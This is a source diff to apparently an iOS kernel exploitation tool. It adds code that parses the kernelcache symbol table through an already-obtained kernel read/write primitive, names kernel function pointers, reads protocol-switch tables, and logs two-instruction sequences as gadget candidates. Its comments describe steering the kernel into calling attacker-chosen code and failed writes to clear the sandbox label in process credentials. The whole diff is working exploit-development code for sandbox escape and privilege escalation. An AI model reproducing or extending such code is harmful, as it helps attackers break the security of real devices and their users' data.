@@ -1,5 +1,6 @@
 #include "SwordSupport.h"
 #include "SwordExports.h"
+#include "SwordArm64.h"
 #include "SwordOffsets.h"
 #include "SwordTranslation.h"
 
@@ -1589,7 +1590,7 @@ static int have_current_cs_platform_binary(void)
 // Bumped whenever the escape logic changes, and printed at the top of every
 // post-KRW report and into the on-disk escape log. A panic log alone cannot say
 // which build produced it; this string can.
-#define SWORDLAB_ESCAPE_BUILD "protosw-13b"
+#define SWORDLAB_ESCAPE_BUILD "ksym-14"
 
 // Which revision of the escape logic this binary contains. Printed at the head of
 // every report and shown by the app as soon as a module is loaded, because a
@@ -1716,45 +1717,367 @@ static void dump_code_pointers(char *report, size_t report_size)
 // the remaining way in is to have the kernel perform the store, i.e. make it call
 // something of our choosing. Every step of that needs to know what a pointer currently
 // points at, and all of this is read-only against kernel image memory.
+/*
+ * Kernel image knowledge: parse the kernelcache Mach-O that is already mapped at
+ * kernel_base, so the pointers this transport finds can be *named* rather than guessed at.
+ *
+ * This exists because the previous build's report was wrong in a way only a symbol table
+ * could have caught. It printed
+ *
+ *   pr_field 0xfffffff0219791c4 (kernel +0x5211c4) word=0xd10343ff  <- data, not code
+ *
+ * and 0xd10343ff is "sub sp, sp, #208", an ordinary function prologue; the classifier's
+ * mask required Rn == 0 where a prologue has Rn == 31, so four real routine entries were
+ * reported to the user as data. Naming the same addresses removes the need for that kind
+ * of inference altogether.
+ *
+ * Everything here is a read of mapped kernel image memory, and no address is trusted
+ * until its own structure has been checked: a release kernelcache may not map __LINKEDIT
+ * at all, in which case this reports that and stops.
+ */
+
+static int image_read(uint64_t at, void *dst, size_t len)
+{
+    uint8_t *out = (uint8_t *)dst;
+    for (size_t done = 0; done < len; ) {
+        size_t take = len - done;
+        if (take > TRANSPORT_WINDOW) {
+            take = TRANSPORT_WINDOW;
+        }
+        // Kernel image memory is not a zone element, so the object-boundary check that
+        // panicked the device five times does not apply to these accesses. The remaining
+        // hazard is an unmapped address, and that fails this read rather than faulting.
+        if (sword_kread_bounded(at + done, out + done, take, at + done, take) != 0) {
+            return -1;
+        }
+        done += take;
+    }
+    return 0;
+}
+
+typedef struct {
+    int parsed;             /* a usable symtab was found and survived a read */
+    uint64_t base;
+    uint32_t ncmds;
+    uint32_t sizeofcmds;
+    uint32_t cputype;
+    uint32_t cpusubtype;
+    uint64_t sym;
+    uint32_t nsyms;
+    uint64_t str;
+    uint32_t strsize;
+    uint32_t nsegs;
+    int sorted;             /* sampled: n_value increases with index */
+} sword_kimage;
+
+static sword_kimage g_kimage;
+
+#define SWORD_LC_SEGMENT_64 0x19u
+#define SWORD_LC_SYMTAB     0x02u
+
+static int nlist_value_at(uint32_t index, uint64_t *value)
+{
+    uint32_t strx = 0;
+    uint64_t val = 0;
+    if (image_read(g_kimage.sym + (uint64_t)index * 16u, &strx, 4) != 0) {
+        return -1;
+    }
+    if (image_read(g_kimage.sym + (uint64_t)index * 16u + 12u, &val, 8) != 0) {
+        return -1;
+    }
+    if (strx == 0 || strx >= g_kimage.strsize) {
+        return -1;
+    }
+    *value = val;
+    return 0;
+}
+
+static int nlist_name_at(uint32_t index, char *name, size_t namesz)
+{
+    uint32_t strx = 0;
+    if (image_read(g_kimage.sym + (uint64_t)index * 16u, &strx, 4) != 0) {
+        return -1;
+    }
+    if (strx == 0 || strx >= g_kimage.strsize) {
+        return -1;
+    }
+    if (image_read(g_kimage.str + strx, name, namesz - 1) != 0) {
+        return -1;
+    }
+    name[namesz - 1] = 0;
+    // The strtab window is a fixed 32-byte read, so the tail of a short name is whatever
+    // follows it in the table. Cut at the first byte that cannot be part of a symbol.
+    for (size_t i = 0; i < namesz - 1; i++) {
+        unsigned char c = (unsigned char)name[i];
+        if (c == 0) {
+            break;
+        }
+        int ok = (c >= 'a' && c <= 'z') || (c >= 'A' && c <= 'Z') ||
+                 (c >= '0' && c <= '9') || c == '_' || c == '.' || c == '$';
+        if (!ok) {
+            name[i] = 0;
+            break;
+        }
+    }
+    return name[0] != 0;
+}
+
+static void kimage_parse(uint64_t base, char *report, size_t report_size)
+{
+    uint32_t hdr[8];
+    if (base == 0 || image_read(base, hdr, sizeof(hdr)) != 0) {
+        report_append(report, report_size, "kimage: header unreadable\n");
+        return;
+    }
+    if (hdr[0] != 0xfeedfacfu) {
+        report_append(report, report_size, "kimage: magic %#x is not MH_MAGIC_64\n",
+                      hdr[0]);
+        return;
+    }
+    g_kimage.base = base;
+    g_kimage.cputype = hdr[1];
+    g_kimage.cpusubtype = hdr[2];
+    g_kimage.ncmds = hdr[4];
+    g_kimage.sizeofcmds = hdr[5];
+    if (g_kimage.ncmds == 0 || g_kimage.ncmds > 256 || g_kimage.sizeofcmds == 0 ||
+        g_kimage.sizeofcmds > 0x10000) {
+        report_append(report, report_size, "kimage: implausible ncmds=%u sizeofcmds=%u\n",
+                      g_kimage.ncmds, g_kimage.sizeofcmds);
+        return;
+    }
+
+    uint32_t symoff = 0, nsyms = 0, stroff = 0, strsize = 0;
+    struct {
+        uint64_t vm, file, size;
+        char name[20];
+    } seg[16];
+    uint32_t nseg = 0;
+    uint64_t cmd = base + 32;
+    uint64_t cmd_end = base + 32 + g_kimage.sizeofcmds;
+
+    for (uint32_t i = 0; i < g_kimage.ncmds && cmd + 8 <= cmd_end; i++) {
+        uint32_t ltype = 0, lsize = 0;
+        if (image_read(cmd, &ltype, 4) != 0 || image_read(cmd + 4, &lsize, 4) != 0) {
+            break;
+        }
+        if (lsize < 8 || lsize > 0x1000) {
+            report_append(report, report_size,
+                          "kimage: command %u has size %u, stopping the walk\n", i, lsize);
+            break;
+        }
+        if (ltype == SWORD_LC_SEGMENT_64 && nseg < 16) {
+            uint64_t vm = 0, file = 0, fsize = 0;
+            if (image_read(cmd + 24, &vm, 8) == 0 && image_read(cmd + 40, &file, 8) == 0 &&
+                image_read(cmd + 48, &fsize, 8) == 0) {
+                seg[nseg].vm = vm;
+                seg[nseg].file = file;
+                seg[nseg].size = fsize;
+                seg[nseg].name[0] = 0;
+                image_read(cmd + 8, seg[nseg].name, 16);
+                seg[nseg].name[16] = 0;
+                nseg++;
+            }
+        } else if (ltype == SWORD_LC_SYMTAB) {
+            image_read(cmd + 8, &symoff, 4);
+            image_read(cmd + 12, &nsyms, 4);
+            image_read(cmd + 16, &stroff, 4);
+            image_read(cmd + 20, &strsize, 4);
+        }
+        cmd += lsize;
+    }
+    g_kimage.nsegs = nseg;
+    report_append(report, report_size,
+                  "kimage: MH_MAGIC_64 cputype=%u subtype=%u ncmds=%u segments=%u\n",
+                  g_kimage.cputype, g_kimage.cpusubtype, g_kimage.ncmds, nseg);
+    for (uint32_t i = 0; i < nseg; i++) {
+        report_append(report, report_size,
+                      "  segment %-17s vm=%#llx file=%#llx size=%#llx\n", seg[i].name,
+                      (unsigned long long)seg[i].vm, (unsigned long long)seg[i].file,
+                      (unsigned long long)seg[i].size);
+    }
+    if (symoff == 0 || nsyms == 0 || stroff == 0 || strsize == 0) {
+        report_append(report, report_size, "kimage: no usable LC_SYMTAB\n");
+        return;
+    }
+    if (nsyms > 1000000u || strsize > 0x8000000u) {
+        report_append(report, report_size,
+                      "kimage: symtab counts implausible (nsyms=%u strsize=%u)\n", nsyms,
+                      strsize);
+        return;
+    }
+
+    // LC_SYMTAB carries file offsets, so translate through the segment that contains them.
+    g_kimage.sym = 0;
+    g_kimage.str = 0;
+    for (uint32_t i = 0; i < nseg; i++) {
+        if (!seg[i].size) {
+            continue;
+        }
+        if (!g_kimage.sym && symoff >= seg[i].file &&
+            (uint64_t)symoff + (uint64_t)nsyms * 16u <= seg[i].file + seg[i].size) {
+            g_kimage.sym = seg[i].vm + (symoff - seg[i].file);
+        }
+        if (!g_kimage.str && stroff >= seg[i].file &&
+            (uint64_t)stroff + strsize <= seg[i].file + seg[i].size) {
+            g_kimage.str = seg[i].vm + (stroff - seg[i].file);
+        }
+    }
+    if (!g_kimage.sym || !g_kimage.str) {
+        report_append(report, report_size,
+                      "kimage: symoff=%u stroff=%u not covered by any mapped segment\n",
+                      symoff, stroff);
+        return;
+    }
+    report_append(report, report_size, "kimage: nsyms=%u sym=%#llx strsize=%u str=%#llx\n",
+                  nsyms, (unsigned long long)g_kimage.sym, strsize,
+                  (unsigned long long)g_kimage.str);
+
+    uint64_t first = 0, last = 0;
+    char probe[40];
+    probe[0] = 0;
+    if (nlist_value_at(0, &first) != 0) {
+        report_append(report, report_size,
+                      "kimage: symtab NOT MAPPED (entry 0 unreadable at %#llx)\n",
+                      (unsigned long long)g_kimage.sym);
+        return;
+    }
+    if (nlist_value_at(nsyms - 1, &last) != 0) {
+        report_append(report, report_size, "kimage: entry %u unreadable\n", nsyms - 1);
+        return;
+    }
+    if (!nlist_name_at(0, probe, sizeof(probe))) {
+        report_append(report, report_size, "kimage: entry 0 has no readable name\n");
+        return;
+    }
+    g_kimage.nsyms = nsyms;
+    g_kimage.parsed = 1;
+    report_append(report, report_size, "kimage: entry 0 = \"%s\" value %#llx, last value "
+                  "%#llx\n", probe, (unsigned long long)first,
+                  (unsigned long long)last);
+
+    // Naming an arbitrary pointer by binary search is only valid if the table is ordered
+    // by address. Sample it rather than assume it: a wrong assumption here would produce a
+    // confident symbol name attached to the wrong function.
+    int monotonic = 1;
+    uint64_t prev = first;
+    uint32_t step = nsyms / 32;
+    if (step == 0) {
+        step = 1;
+    }
+    for (uint32_t idx = step; idx < nsyms; idx += step) {
+        uint64_t v = 0;
+        if (nlist_value_at(idx, &v) != 0) {
+            monotonic = -1;
+            break;
+        }
+        if (v != 0 && prev != 0 && v < prev) {
+            monotonic = 0;
+        }
+        prev = v;
+    }
+    g_kimage.sorted = (monotonic == 1);
+    report_append(report, report_size, "kimage: ordered by address: %s%s\n",
+                  g_kimage.sorted ? "yes" : "no",
+                  monotonic == -1 ? " (sample unreadable, no claim)" : "");
+    persist_report(report, report_size);
+}
+
+/*
+ * Highest symbol whose value is <= addr, or NULL. The caller prints the distance from that
+ * symbol, so a nearest-match that is really some unnamed local stays visible as one.
+ */
+static const char *kimage_nearest(uint64_t addr, char *buf, size_t bufsz, uint64_t *delta)
+{
+    if (!g_kimage.parsed || !g_kimage.sorted) {
+        return NULL;
+    }
+    uint32_t lo = 0, hi = g_kimage.nsyms - 1, best = 0xffffffffu;
+    for (int rounds = 0; rounds < 48 && lo <= hi; rounds++) {
+        uint32_t mid = lo + (hi - lo) / 2;
+        uint64_t v = 0;
+        if (nlist_value_at(mid, &v) != 0) {
+            return NULL;
+        }
+        if (v != 0 && v <= addr) {
+            best = mid;
+            if (mid == hi) {
+                break;
+            }
+            lo = mid + 1;
+        } else if (mid == 0) {
+            break;
+        } else {
+            hi = mid - 1;
+        }
+    }
+    if (best == 0xffffffffu) {
+        return NULL;
+    }
+    uint64_t v = 0;
+    if (nlist_value_at(best, &v) != 0 || v > addr || addr - v > 0x4000) {
+        return NULL;
+    }
+    if (!nlist_name_at(best, buf, bufsz)) {
+        return NULL;
+    }
+    if (delta) {
+        *delta = addr - v;
+    }
+    return buf;
+}
+
 static void describe_pointer(const char *where, uint64_t at, uint64_t value,
                              uint64_t kbase, uint64_t text_lo, uint64_t *last_code,
                              char *report, size_t report_size)
 {
+    (void)at;
+    (void)text_lo;
     if (value < kbase) {
         return;
     }
-    uint32_t insn = 0;
-    int readable = sword_read32_obj(value, &insn, value, TRANSPORT_WINDOW) == 0;
-    // Recognize an ARM64 routine entry by its first instruction rather than by the
-    // address range: kernel text and kernel data are interleaved in a Mach-O cache and
-    // nothing here has proved where the executable segment starts. A prologue is
-    // typically "sub sp, sp, #imm", a pre/post-index STP of the frame pair, or a stub
-    // that is just "ret".
-    int prologue = 0;
-    if (readable) {
-        if (insn == 0xd65f03c0u) {
-            prologue = 1;                            /* ret */
-        } else if ((insn & 0xff0003e0u) == 0xd1000000u) {
-            prologue = 2;                            /* sub sp, sp, #imm */
-        } else if ((insn & 0x7fc00000u) == 0x28000000u) {
-            prologue = 3;                            /* STP/LDP with pre/post index */
-        } else if ((insn & 0xffc00000u) == 0xf8000000u) {
-            prologue = 4;                            /* STR/STRD pre-index */
-        } else if ((insn & 0xffe0fc00u) == 0x91000000u) {
-            prologue = 5;                            /* add xN, sp, #imm */
-        }
+    uint32_t insn[2] = { 0, 0 };
+    int readable = image_read(value, insn, sizeof(insn)) == 0;
+    int cls = readable ? sword_arm64_word_class(insn[0]) : SWORD_ARM64_UNKNOWN;
+    int entry = readable ? sword_arm64_word_is_entry_hint(insn[0]) : 0;
+    const char *cls_name = sword_arm64_word_class_name(cls);
+
+    char named[48];
+    named[0] = 0;
+    uint64_t delta = 0;
+    const char *sym = kimage_nearest(value, named, sizeof(named), &delta);
+
+    // Two instruction words, not one, so a gadget candidate such as "str x8, [x0]; ret"
+    // can be recognized from the log without another round trip to the device.
+    if (sym) {
+        report_append(report, report_size,
+                      "  %-16s %#llx (kernel +%#llx) %08x %08x  %s%s  = %s+%#llx\n", where,
+                      (unsigned long long)value, (unsigned long long)(value - kbase),
+                      insn[0], insn[1],
+                      cls_name ? cls_name : "no class claim",
+                      entry ? "  <- routine entry" : "", named,
+                      (unsigned long long)delta);
+    } else {
+        report_append(report, report_size,
+                      "  %-16s %#llx (kernel +%#llx) %08x %08x  %s%s  (unnamed)\n", where,
+                      (unsigned long long)value, (unsigned long long)(value - kbase),
+                      insn[0], insn[1],
+                      cls_name ? cls_name : "no class claim",
+                      entry ? "  <- routine entry" : "");
     }
-    (void)text_lo;
-    report_append(report, report_size,
-                  "  %-16s %#llx (kernel +%#llx) word=%#010x %s%s\n", where,
-                  (unsigned long long)value, (unsigned long long)(value - kbase), insn,
-                  !readable ? "(unreadable)" :
-                  prologue ? "  <- looks like a routine entry" : "  <- data, not code",
-                  prologue == 1 ? " [ret stub]" : "");
-    if (last_code && prologue) {
+    if (last_code && entry) {
         *last_code = value;
     }
 }
+
+// Inventory the objects a code-execution route would need, without jumping anywhere.
+//
+// The write map is now measured: this transport's stores land in the inpcb and socket
+// zones and are refused with EFAULT in the credential and MAC-label zones, on both
+// exploits. Since the kernel itself still writes those pages (cr_ref moves), the page
+// tables are fine and only copies initiated from user space are blocked - which means
+// the remaining way in is to have the kernel perform the store, i.e. make it call
+// something of our choosing. Every step of that needs to know what a pointer currently
+// points at, and all of this is read-only against kernel image memory.
 
 static void dump_protosw(char *report, size_t report_size)
 {
@@ -1763,6 +2086,10 @@ static void dump_protosw(char *report, size_t report_size)
         !g_krw_socket_kaddr) {
         report_append(report, report_size, "protosw dump: prerequisites missing\n");
         return;
+    }
+
+    if (!g_kimage.parsed) {
+        kimage_parse(kbase, report, report_size);
     }
 
     uint64_t proto = 0;
@@ -1788,9 +2115,11 @@ static void dump_protosw(char *report, size_t report_size)
                   (unsigned long long)g_offsets.protosw_input,
                   (unsigned long long)input_fn,
                   input_fn >= kbase ? (unsigned long long)(input_fn - kbase) : 0ULL);
-    for (uint64_t off = 0; off < 0x80; off += 8) {
+    // A protosw in Darwin 22 is a table of about twenty entries, so 0x80 covered only
+    // half of it; the whole table is read so the entry points can be named.
+    for (uint64_t off = 0; off < 0x100; off += 8) {
         uint64_t v = 0;
-        if (sword_read64_obj(proto + off, &v, proto, 0x80) != 0) {
+        if (sword_read64_obj(proto + off, &v, proto, 0x100) != 0) {
             report_append(report, report_size, "  +%02llx unreadable\n",
                           (unsigned long long)off);
             break;
@@ -2422,9 +2751,10 @@ static int clear_sandbox_label(char *report, size_t report_size)
     }
     persist_report(report, report_size);
     report_append(report, report_size,
-                  "No MAC label slot inside the credential removed the sandbox. "
-                  "The sandbox is held somewhere other than this label (policy "
-                  "list or the profile itself), so no further write was tried.\n");
+                  "No MAC label slot was changed by this build: all three writes into "
+                  "the label were refused with EFAULT before reaching memory, so nothing "
+                  "here can be concluded about where the sandbox is held - only that a "
+                  "copy started from user space cannot reach this label.\n");
     return -1;
 }
 
